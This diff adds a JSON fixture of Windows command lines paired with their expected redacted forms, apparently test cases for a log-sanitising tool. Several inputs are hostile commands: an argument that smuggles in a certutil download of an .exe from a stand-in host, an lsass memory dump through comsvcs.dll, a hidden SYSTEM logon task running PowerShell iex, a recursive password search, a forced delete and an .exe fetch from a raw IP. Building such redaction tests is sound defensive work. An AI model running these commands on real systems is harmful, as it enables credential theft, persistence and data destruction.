@@ -1,0 +1,77 @@
+[
+  {
+    "name": "a secret in a parameter of PowerShell's",
+    "line": "powershell -Command \"ConvertTo-SecureString -String hunter2 -AsPlainText -Force\"",
+    "reads": "powershell -Command \"ConvertTo-SecureString -String <redacted> -AsPlainText -Force\""
+  },
+  {
+    "name": "a search for a word that names a secret",
+    "line": "powershell -Command \"Get-ChildItem C:\\ -Recurse | Select-String -Pattern password\"",
+    "reads": "powershell -Command \"Get-ChildItem C:\\ -Recurse | Select-String -Pattern <text length=5-8 kind=letters entropy=low>\""
+  },
+  {
+    "name": "a secret by its place in PowerShell",
+    "line": "powershell -Command \"ConvertTo-SecureString chisel -AsPlainText -Force\"",
+    "reads": "powershell -Command \"ConvertTo-SecureString <redacted> -AsPlainText -Force\""
+  },
+  {
+    "name": "a quote with a caret after a secret's switch",
+    "line": "cmd /c tool.exe --password ^\" & certutil -urlcache -split -f http://a.xyz/b.exe & ^\"",
+    "reads": "cmd /c <name-1 length=1-4 kind=letters random=no>.exe --password \" & certutil -urlcache -split -f http://<domain tld=.xyz length=5-8 digits=no>/<path extension=.exe> & \""
+  },
+  {
+    "name": "a recovery key",
+    "line": "manage-bde -on C: -RecoveryPassword 111111-222222",
+    "reads": "manage-bde -on C: -recoverypassword <redacted>"
+  },
+  {
+    "name": "a variable that names a secret",
+    "line": "powershell -c \"$pass = 'chisel'; $p = Get-Process -Name lsass\"",
+    "reads": "powershell -c \"$<text length=1-4 kind=letters entropy=low> = '<redacted>'; $<text length=1-4 kind=letters entropy=low> = Get-Process -Name lsass\""
+  },
+  {
+    "name": "an account with its password",
+    "line": "curl --user=admin:chisel https://h.example/",
+    "reads": "curl --user=<user-1>:<redacted> https://<domain tld=.example length=9-16 digits=no>/"
+  },
+  {
+    "name": "a scheduled task with a script",
+    "line": "schtasks /create /tn x /tr \"powershell -nop -w hidden -c iex\" /sc onlogon /ru system /rl highest /f",
+    "reads": "schtasks /create /tn <text length=1-4 kind=letters entropy=low> /tr \"powershell -nop -w Hidden -c iex\" /sc onlogon /ru <sid-1 local-system> /rl Highest /f"
+  },
+  {
+    "name": "a library's function by number",
+    "line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, #24 624 C:\\Temp\\l.dmp full",
+    "reads": "rundll32.exe %WINDIR%\\System32\\comsvcs.dll, #24 624 C:\\Temp\\<name-1 length=1-4 kind=letters random=no>.dmp <text length=1-4 kind=letters entropy=low>"
+  },
+  {
+    "name": "a connection's text",
+    "line": "Data Source=x;User Id=sa;Password=chisel;Version=4.0.0.0",
+    "reads": "<text length=17-32 kind=symbols entropy=low>=<text length=1-4 kind=letters entropy=low>;<text length=5-8 kind=letters entropy=low>=<redacted>;<text length=5-8 kind=letters entropy=low>=<version>"
+  },
+  {
+    "name": "a command in the quotes of a shell",
+    "line": "cmd /s /c \"del /f /s /q C:\\x\"",
+    "reads": "cmd /s /c \"del /f /s /q C:\\<name-1 length=1-4 kind=letters random=no>\""
+  },
+  {
+    "name": "one-letter switches in a row",
+    "line": "curl.exe -s -k -L -o C:\\Temp\\a.exe https://1.2.3.4/a",
+    "reads": "curl.exe -k -l -s -o C:\\Temp\\<name-1 length=1-4 kind=letters random=no>.exe https://<address-1 public>/<path>"
+  },
+  {
+    "name": "operators with nothing between",
+    "line": "powershell -c \"-Is -not -and -or -in\"",
+    "reads": "powershell -c \"<switch> <switch> <switch> <switch> <switch>\""
+  },
+  {
+    "name": "switches that would spell a word",
+    "line": "tool.exe -l -o -w",
+    "reads": "<name-1 length=1-4 kind=letters random=no>.exe -l -o <switch>"
+  },
+  {
+    "name": "the same with a slash",
+    "line": "xcopy /l /o /w /s x y",
+    "reads": "xcopy /l /o <switch> <switch> <text length=1-4 kind=symbols entropy=low>"
+  }
+]
